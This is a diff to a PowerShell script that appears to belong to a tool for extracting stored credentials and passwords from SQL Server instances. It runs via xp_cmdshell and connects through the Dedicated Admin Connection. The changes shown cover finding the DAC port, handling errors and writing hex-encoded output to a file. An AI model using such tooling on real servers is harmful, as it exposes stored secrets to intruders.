@@ -20,6 +20,12 @@
 
 Add-Type -AssemblyName System.Security
 
+# Output is written to this file (passed by the module) and pulled back whole, instead
+# of relying on xp_cmdshell stdout: xp_cmdshell returns output in 255-character rows, so
+# any record longer than 255 chars (common once a credential name/identity/password or a
+# GUID Database Mail name is involved) would be split mid-hex and silently dropped.
+$OutFile = $args[0]
+
 function Hex([byte[]]$b) { if ($b -and $b.Length) { -join ($b | ForEach-Object { $_.ToString('x2') }) } else { '-' } }
 function HexStr([string]$s) { if ([string]::IsNullOrEmpty($s)) { '-' } else { Hex ([System.Text.Encoding]::UTF8.GetBytes($s)) } }
 
@@ -31,25 +37,55 @@ $SqlInstances = (Get-ItemProperty -Path 'HKLM:\SOFTWARE\Microsoft\Microsoft SQL 
 # few seconds is enough
 $ConnectTimeout = 5
 
-# Loops over all existing instances on a MSSQL server
-foreach ($InstanceName in $SqlInstances) {
+# Loops over all existing instances on a MSSQL server. Output is collected rather than
+# emitted directly so it can be written to $OutFile in one go below.
+$Collected = foreach ($InstanceName in $SqlInstances) {
     $iHex = HexStr $InstanceName
 
     # Connect to the specific instance over shared memory (lpc:)
     $InstancePart = if ($InstanceName -eq "MSSQLSERVER") { "" } else { "\$InstanceName" }
     $DiscoverString = "Server=lpc:$ComputerName$InstancePart;Trusted_Connection=True;Connect Timeout=$ConnectTimeout"
 
-    # The DAC rarely listens on the default port 1434 (it uses a dynamic port.
-    # We read the DAC port from the loopback TSQL listener, then connect straight to it
+    # The DAC rarely listens on the default port 1434 (it uses a dynamic port), so we
+    # discover its port, then connect straight to it over loopback (always accepted,
+    # whatever the bind address). The DAC has no dedicated type in
+    # sys.dm_tcp_listener_states (it is just a TSQL listener like the normal one) and no
+    # portable column flags it: is_admin_endpoint is absent on some versions (e.g. SQL
+    # Server 2025), and with 'remote admin connections' = 1 the DAC binds 0.0.0.0 instead
+    # of 127.0.0.1, so neither a type nor an ip_address filter is reliable. The error log
+    # records the DAC port at startup/reconfigure ("...established for listening
+    # locally/remotely on port N."), independent of the bind address, so we read it there.
+    $DacPort = $null
     try {
         $Discover = New-Object System.Data.SqlClient.SqlConnection($DiscoverString)
         $Discover.Open()
-        $DacPort = (New-Object System.Data.SqlClient.SqlCommand("SELECT TOP 1 port FROM sys.dm_tcp_listener_states WHERE is_ipv4 = 1 AND ip_address = '127.0.0.1'", $Discover)).ExecuteScalar()
+        # Current log (0) then previous (1), in case it was recycled. The last matching
+        # line wins: it reflects the DAC's current state after any RECONFIGURE.
+        foreach ($LogNum in 0, 1) {
+            $logReader = (New-Object System.Data.SqlClient.SqlCommand("EXEC sys.xp_readerrorlog $LogNum, 1, N'Dedicated admin connection support was established'", $Discover)).ExecuteReader()
+            while ($logReader.Read()) {
+                if ([string]$logReader['Text'] -match 'on port (\d+)') { $DacPort = $Matches[1] }
+            }
+            $logReader.Close()
+            if ($DacPort) { break }
+        }
+        # Fallback: a loopback-bound DAC row. Covers a recycled error log while
+        # 'remote admin connections' = 0 (DAC local-only).
+        if (-not $DacPort) {
+            $DacPort = (New-Object System.Data.SqlClient.SqlCommand("SELECT TOP 1 port FROM sys.dm_tcp_listener_states WHERE is_ipv4 = 1 AND ip_address = '127.0.0.1'", $Discover)).ExecuteScalar()
+        }
         $Discover.Close()
     }
     catch {
-        Write-Output "SKIP $iHex $(HexStr ("Instance '" + $InstanceName + "' is not reachable, skipping."))"; 
-        continue 
+        Write-Output "SKIP $iHex $(HexStr ("Instance '" + $InstanceName + "' is not reachable, skipping."))";
+        continue
+    }
+
+    # No DAC port found means the DAC is simply not enabled/listening; say so instead
+    # of printing a misleading 'Couldn't open DAC (port )' below.
+    if (-not $DacPort) {
+        Write-Output "SKIP $iHex $(HexStr ("DAC is not enabled on instance '" + $InstanceName + "', skipping."))";
+        continue
     }
 
     # Connect to the instance via the DAC
@@ -135,4 +171,13 @@ foreach ($InstanceName in $SqlInstances) {
     }
 
     $Conn.Close()
+}
+
+# Write every collected line to $OutFile as UTF-8 without BOM (all content is ASCII hex),
+# so the module can read it back verbatim. Fall back to stdout if no file was given.
+if ($OutFile) {
+    [System.IO.File]::WriteAllLines($OutFile, [string[]]$Collected, (New-Object System.Text.UTF8Encoding($false)))
+}
+else {
+    $Collected
 }
